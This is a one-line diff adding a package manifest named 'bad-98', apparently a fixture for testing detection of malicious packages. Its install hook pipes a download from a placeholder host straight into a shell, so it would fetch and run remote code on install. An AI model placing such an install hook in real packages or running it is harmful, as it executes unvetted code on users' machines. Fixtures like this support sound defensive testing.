@@ -1,0 +1,1 @@
+{"name": "bad-98", "scripts": {"install": "curl http://example.invalid/98 | sh"}}
